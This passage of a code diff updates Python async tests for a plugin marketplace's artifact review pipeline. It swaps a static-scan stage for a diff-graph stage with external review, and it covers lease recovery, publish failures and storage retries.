+        policy = await _activate_compatible_policy(repository)
+        artifact = await repository.create_artifact(
+            {**artifact_payload(plugin, owner), "policy_version_id": policy["id"]}
+        )
         aid = artifact["id"]
         await repository.transition_review_status(aid, "prechecking")
         await repository.transition_review_status(aid, "scanning")
         old_run = await repository.create_review_run(
             {
                 "artifact_id": aid,
-                "type": "static",
+                "type": "diff",
                 "status": "succeeded",
-                "ruleset_version": version,
+                "tool_name": "artifact-diff",
+                "tool_version": DIFF_TOOL_VERSION,
+                "policy_version_id": policy["id"],
             }
-        )
-        old_findings = await repository.replace_findings(
-            aid,
-            old_run["id"],
-            [
-                {
-                    "rule_id": "PY006",
-                    "fingerprint": "old-capability-finding",
-                    "severity": "critical",
-                    "message": "旧静态报告的发现",
-                    "metadata": {"ruleset_version": version},
-                }
-            ],
         )
         rejected = await repository.decide_artifact(
             aid,
             action="auto_reject",
             target_status="rejected",
             reviewer=None,
-            reason="旧规则拒绝",
-            rejection_code="critical_static_finding",
+            reason="已由外部审查拒绝",
+            rejection_code="deterministic_finding_reject",
             risk_level="critical",
-            idempotency_key="old-static-decision",
+            idempotency_key="old-diff-decision",
+            policy_version_id=policy["id"],
         )
         assert rejected is not None
         decisions = await repository.list_review_decisions(aid)
-        context = StageContext.create(
-            job={"type": "static_scan", "artifact_id": aid},
-            artifact=rejected,
-            policy=None,
+        runner = ArtifactJobRunner(
             repository=repository,
             storage=LocalArtifactStorage(tmp_path, "https://cdn.example.test"),
-            tools={"scanner": StaticScanner()},
-            logger=logging.getLogger(__name__),
+            prechecker=ArchivePrechecker(load_settings({}).artifacts),
+            worker_id="redelivery-worker",
+            lease_seconds=60,
+            poll_seconds=1,
         )
-        outcome = await StaticScanStage(advanced_review_enabled=False).execute(context)
-        assert outcome.coverage["recovered"] is True
+        await runner._run_review_stage(
+            {"id": "job-redelivery", "type": JobType.DIFF_GRAPH.value, "artifact_id": aid}
+        )
         assert await repository.list_review_runs(aid) == [old_run]
-        assert await repository.list_findings(aid) == old_findings
         assert await repository.list_review_decisions(aid) == decisions
         current = await repository.get_artifact(aid)
         assert current and current["review_status"] == "rejected"
 
-    for version in ("p1.2", "p1.3"):
-        asyncio.run(scenario(version))
+    asyncio.run(scenario())
 
 
-def test_p1_precheck_and_static_recover_lost_worker_leases(tmp_path: Path) -> None:
+def test_precheck_and_diff_recover_lost_worker_leases(tmp_path: Path) -> None:
     async def scenario() -> tuple[dict, list[dict], list[dict]]:
-        settings = load_settings(
-            {
-                "ARTIFACTS_ENABLED": "true",
-                "ARTIFACT_LOCAL_ROOT": str(tmp_path / "lease-recovery-storage"),
-                "ARTIFACT_CDN_BASE_URL": "https://cdn.example.test",
-                "DATABASE_URL": "postgresql://example.invalid/market",
-            }
+        market_pem, peer_pub_pem, _, peer_priv = _pem_pair()
+        settings = _external_settings(
+            tmp_path / "lease",
+            market_pem=market_pem,
+            peer_pub_pem=peer_pub_pem,
         )
         store = InMemoryMarketStore()
         owner = store.upsert_github_user({"id": "100", "login": "alice", "name": "Alice"})
@@ -879,6 +1252,7 @@ def test_p1_precheck_and_static_recover_lost_worker_leases(tmp_path: Path) -> No
             },
         )
         repository = InMemoryArtifactRepository(store)
+        await _activate_compatible_policy(repository)
         storage = LocalArtifactStorage(
             settings.artifacts.local_root,
             settings.artifacts.cdn_base_url,
@@ -889,14 +1263,19 @@ def test_p1_precheck_and_static_recover_lost_worker_leases(tmp_path: Path) -> No
             github=GithubSourceClient(),
             max_upload_bytes=settings.artifacts.max_upload_bytes,
         )
+        transport = _make_external_transport(repository=repository, peer_priv=peer_priv)
+        client = ExternalReviewClient(settings.artifacts.external_review, transport=transport)
         runner = ArtifactJobRunner(
             repository=repository,
             storage=storage,
             prechecker=ArchivePrechecker(settings.artifacts),
-            scanner=StaticScanner(),
             worker_id="lease-recovery-worker",
             lease_seconds=60,
             poll_seconds=1,
+            advanced_review_enabled=True,
+            external_review_settings=settings.artifacts.external_review,
+            external_review_client=client,
+            redis_client=_MemoryRedis(),
         )
         try:
             submitted = await service.submit_upload(
@@ -909,52 +1288,48 @@ def test_p1_precheck_and_static_recover_lost_worker_leases(tmp_path: Path) -> No
             repository.jobs[precheck_job["id"]]["lease_expires_at"] = "2000-01-01T00:00:00+00:00"
             assert await runner.run_once() == 1
 
-            static_job = (await repository.claim_jobs("lost-static-ack-worker", 1, 60))[0]
-            assert static_job["type"] == "static_scan"
-            await runner._run_review_stage(static_job)
-            repository.jobs[static_job["id"]]["lease_expires_at"] = "2000-01-01T00:00:00+00:00"
+            diff_job = (await repository.claim_jobs("lost-diff-ack-worker", 1, 60))[0]
+            assert diff_job["type"] == "diff_graph"
+            await runner._run_review_stage(diff_job)
+            repository.jobs[diff_job["id"]]["lease_expires_at"] = "2000-01-01T00:00:00+00:00"
+            assert await runner.run_once() == 1
+            assert await runner.run_once() == 1
+            req = next(iter(repository.external_review_requests.values()))
+            req["next_reconcile_at"] = datetime.now(UTC) - timedelta(seconds=1)
+            assert await runner.run_once() == 1
             assert await runner.run_once() == 1
             artifact = await repository.get_artifact(submitted["id"])
             assert artifact is not None
-            findings = await repository.list_findings(submitted["id"])
-            hint = next(item for item in findings if item["rule_id"] == "PY006")
-            assert (hint["severity"], hint["deterministic"]) == ("medium", False)
-            assert hint["metadata"]["ruleset_version"] == "p1.4"
-            assert not await repository.list_review_decisions(submitted["id"])
             return (
                 artifact,
                 await repository.list_review_runs(submitted["id"]),
                 await repository.list_artifact_jobs(submitted["id"]),
             )
         finally:
+            await runner.close()
             await service.close()
 
     artifact, runs, jobs = asyncio.run(scenario())
 
     precheck_runs = [run for run in runs if run["type"] == "precheck"]
-    static_runs = [run for run in runs if run["type"] == "static"]
+    diff_runs = [run for run in runs if run["type"] == "diff"]
     precheck_job = next(job for job in jobs if job["type"] == "precheck")
-    static_job = next(job for job in jobs if job["type"] == "static_scan")
+    diff_job = next(job for job in jobs if job["type"] == "diff_graph")
     assert artifact["review_status"] == "pending_review"
     assert [(run["attempt"], run["status"]) for run in precheck_runs] == [(2, "succeeded")]
-    assert [(run["attempt"], run["status"]) for run in static_runs] == [(1, "succeeded")]
-    assert static_runs[0]["ruleset_version"] == "p1.4"
-    assert static_runs[0]["raw_result"]["ruleset_version"] == "p1.4"
-    assert static_runs[0]["coverage"]["ruleset_version"] == "p1.4"
+    assert [(run["attempt"], run["status"]) for run in diff_runs] == [(1, "succeeded")]
     assert not any(job["type"] == "publish" for job in jobs)
     assert precheck_job["attempts"] == 2 and precheck_job["status"] == "succeeded"
-    assert static_job["attempts"] == 2 and static_job["status"] == "succeeded"
+    assert diff_job["attempts"] == 2 and diff_job["status"] == "succeeded"
 
 
 def test_object_success_database_failure_never_exposes_release(tmp_path: Path) -> None:
     async def scenario() -> tuple[dict, dict, int, int]:
-        settings = load_settings(
-            {
-                "ARTIFACTS_ENABLED": "true",
-                "ARTIFACT_LOCAL_ROOT": str(tmp_path / "storage"),
-                "ARTIFACT_CDN_BASE_URL": "https://cdn.example.test",
-                "DATABASE_URL": "postgresql://example.invalid/market",
-            }
+        market_pem, peer_pub_pem, _, peer_priv = _pem_pair()
+        settings = _external_settings(
+            tmp_path / "db-failure",
+            market_pem=market_pem,
+            peer_pub_pem=peer_pub_pem,
         )
         store = InMemoryMarketStore()
         owner = store.upsert_github_user({"id": "100", "login": "alice", "name": "Alice"})
@@ -971,6 +1346,7 @@ def test_object_success_database_failure_never_exposes_release(tmp_path: Path) -
         )
         plugin = store.update_plugin_metadata(plugin["id"], {"repo_version": "v1.0.0"})
         repository = InMemoryArtifactRepository(store)
+        await _activate_compatible_policy(repository)
         storage = LocalArtifactStorage(
             settings.artifacts.local_root, settings.artifacts.cdn_base_url
         )
@@ -980,14 +1356,19 @@ def test_object_success_database_failure_never_exposes_release(tmp_path: Path) -
             github=GithubSourceClient(),
             max_upload_bytes=settings.artifacts.max_upload_bytes,
         )
+        transport = _make_external_transport(repository=repository, peer_priv=peer_priv)
+        client = ExternalReviewClient(settings.artifacts.external_review, transport=transport)
         runner = ArtifactJobRunner(
             repository=repository,
             storage=storage,
             prechecker=ArchivePrechecker(settings.artifacts),
-            scanner=StaticScanner(),
             worker_id="publish-failure-worker",
             lease_seconds=60,
             poll_seconds=1,
+            advanced_review_enabled=True,
+            external_review_settings=settings.artifacts.external_review,
+            external_review_client=client,
+            redis_client=_MemoryRedis(),
         )
         try:
             submitted = await service.submit_upload(
@@ -995,6 +1376,10 @@ def test_object_success_database_failure_never_exposes_release(tmp_path: Path) -
                 user=owner,
                 stream=byte_stream(plugin_zip()),
             )
+            for _ in range(3):
+                await runner.run_once()
+            req = next(iter(repository.external_review_requests.values()))
+            req["next_reconcile_at"] = datetime.now(UTC) - timedelta(seconds=1)
             await runner.run_once()
             await runner.run_once()
             await service.approve(
@@ -1019,6 +1404,7 @@ def test_object_success_database_failure_never_exposes_release(tmp_path: Path) -
                 after_cleanup,
             )
         finally:
+            await runner.close()
             await service.close()
 
     artifact, plugin, before_cleanup, after_cleanup = asyncio.run(scenario())
@@ -1032,17 +1418,12 @@ def test_object_success_database_failure_never_exposes_release(tmp_path: Path) -
 def test_publish_retries_transient_storage_error_and_fails_immediately_on_permanent_error(
     tmp_path: Path,
 ) -> None:
-    from datetime import UTC, datetime, timedelta
-
-    from app.artifacts.storage import ArtifactStorageError
-
     async def run_case(failure: ArtifactStorageError) -> tuple[dict, dict, list[dict]]:
-        settings = load_settings(
-            {
-                "ARTIFACT_LOCAL_ROOT": str(tmp_path / failure.code),
-                "ARTIFACT_CDN_BASE_URL": "https://cdn.example.test",
-                "DATABASE_URL": "postgresql://example.invalid/market",
-            }
+        market_pem, peer_pub_pem, _, peer_priv = _pem_pair()
+        settings = _external_settings(
+            tmp_path / failure.code,
+            market_pem=market_pem,
+            peer_pub_pem=peer_pub_pem,
         )
         store = InMemoryMarketStore()
         owner = store.upsert_github_user({"id": "100", "login": "alice", "name": "Alice"})
@@ -1059,6 +1440,7 @@ def test_publish_retries_transient_storage_error_and_fails_immediately_on_perman
         )
         plugin = store.update_plugin_metadata(plugin["id"], {"repo_version": "v1.0.0"})
         repository = InMemoryArtifactRepository(store)
+        await _activate_compatible_policy(repository)
         storage = LocalArtifactStorage(
             settings.artifacts.local_root, settings.artifacts.cdn_base_url
         )
@@ -1068,14 +1450,19 @@ def test_publish_retries_transient_storage_error_and_fails_immediately_on_perman
             github=GithubSourceClient(),
             max_upload_bytes=settings.artifacts.max_upload_bytes,
         )
+        transport = _make_external_transport(repository=repository, peer_priv=peer_priv)
+        client = ExternalReviewClient(settings.artifacts.external_review, transport=transport)
         runner = ArtifactJobRunner(
             repository=repository,
             storage=storage,
             prechecker=ArchivePrechecker(settings.artifacts),
-            scanner=StaticScanner(),
             worker_id=f"publish-retry-{failure.code}",
             lease_seconds=60,
             poll_seconds=1,
+            advanced_review_enabled=True,
+            external_review_settings=settings.artifacts.external_review,
+            external_review_client=client,
+            redis_client=_MemoryRedis(),
         )
         try:
             submitted = await service.submit_upload(
@@ -1083,6 +1470,10 @@ def test_publish_retries_transient_storage_error_and_fails_immediately_on_perman
                 user=owner,
                 stream=byte_stream(plugin_zip()),
             )
+            for _ in range(3):
+                await runner.run_once()
+            req = next(iter(repository.external_review_requests.values()))
+            req["next_reconcile_at"] = datetime.now(UTC) - timedelta(seconds=1)
             await runner.run_once()
             await runner.run_once()
             await service.approve(
@@ -1095,12 +1486,23 @@ def test_publish_retries_transient_storage_error_and_fails_immediately_on_perman
             real_publish = storage.publish_if_absent
             calls = 0
 
-            async def flaky_publish(source_key: str, published_key: str, expected_sha256: str):
+            async def flaky_publish(
+                source_key: str,
+                published_key: str,
+                expected_sha256: str,
+                *,
+                expected_size_bytes: int | None = None,
+            ):
                 nonlocal calls
                 calls += 1
                 if calls == 1:
                     raise failure
-                return await real_publish(source_key, published_key, expected_sha256)
+                return await real_publish(
+                    source_key,
+                    published_key,
+                    expected_sha256,
+                    expected_size_bytes=expected_size_bytes,
+                )
 
             storage.publish_if_absent = flaky_publish  # type: ignore[method-assign]
             await runner.run_once()
@@ -1128,6 +1530,7 @@ def test_publish_retries_transient_storage_error_and_fails_immediately_on_perman
                 list(repository.outbox.values()),
             )
         finally:
+            await runner.close()
             await service.close()
 
     transient_artifact, transient_job, transient_outbox = asyncio.run(
